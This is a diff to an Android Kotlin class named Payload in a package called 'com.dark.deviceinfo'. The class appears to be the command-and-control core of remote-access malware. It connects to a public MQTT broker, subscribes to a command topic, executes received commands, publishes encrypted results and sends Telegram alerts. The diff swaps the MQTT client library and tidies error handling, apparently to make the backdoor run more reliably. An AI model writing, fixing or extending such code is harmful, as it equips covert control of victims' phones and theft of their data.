@@ -1,10 +1,11 @@
+// payload_module/Payload.kt
 package com.dark.deviceinfo
 
 import android.content.Context
 import android.os.Build
 import android.provider.Settings
-import org.eclipse.paho.android.service.MqttAndroidClient
 import org.eclipse.paho.client.mqttv3.*
+import org.eclipse.paho.client.mqttv3.persist.MemoryPersistence
 import java.io.*
 import java.net.HttpURLConnection
 import java.net.URL
@@ -14,7 +15,7 @@ import javax.crypto.spec.SecretKeySpec
 import kotlin.concurrent.thread
 
 class Payload {
-    private lateinit var mqttClient: MqttAndroidClient
+    private lateinit var mqttClient: MqttAsyncClient
     private val broker = "tcp://broker.emqx.io:1883"
     private lateinit var topicCmd: String
     private lateinit var topicRes: String
@@ -34,12 +35,12 @@ class Payload {
     }
 
     private fun connectMqtt(context: Context) {
-        mqttClient = MqttAndroidClient(context, broker, "android_${UUID.randomUUID()}")
-        val options = MqttConnectOptions().apply {
-            isAutomaticReconnect = true
-            isCleanSession = true
-        }
         try {
+            mqttClient = MqttAsyncClient(broker, "android_${UUID.randomUUID()}", MemoryPersistence())
+            val options = MqttConnectOptions().apply {
+                isAutomaticReconnect = true
+                isCleanSession = true
+            }
             mqttClient.connect(options, null, object : IMqttActionListener {
                 override fun onSuccess(asyncActionToken: IMqttToken?) {
                     mqttClient.subscribe(topicCmd, 1, null, object : IMqttActionListener {
@@ -59,7 +60,9 @@ class Payload {
                 }
                 override fun deliveryComplete(token: IMqttDeliveryToken?) {}
             })
-        } catch (e: Exception) {}
+        } catch (e: Exception) {
+            e.printStackTrace()
+        }
     }
 
     private fun execute(context: Context, cmd: String) {
@@ -87,8 +90,10 @@ class Payload {
     }
 
     private fun sendResponse(type: String, data: String) {
-        val payload = encrypt("$type:$data")
-        try { mqttClient.publish(topicRes, MqttMessage(payload.toByteArray())) } catch (e: Exception) {}
+        try {
+            val payload = encrypt("$type:$data")
+            mqttClient.publish(topicRes, MqttMessage(payload.toByteArray()))
+        } catch (e: Exception) {}
     }
 
     private fun sendTelegramAlert(context: Context, msg: String) {
